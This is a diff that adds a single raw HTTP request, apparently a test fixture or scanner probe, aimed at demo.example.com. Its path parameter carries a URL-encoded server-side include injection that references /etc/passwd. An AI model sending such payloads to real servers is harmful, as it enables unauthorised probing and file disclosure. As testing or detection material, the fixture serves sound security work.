@@ -1,0 +1,4 @@
+GET /a?path=%3C%21--%23flastmod%2Bfile%3D%22%2Fetc%2Fpasswd%22--%3E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
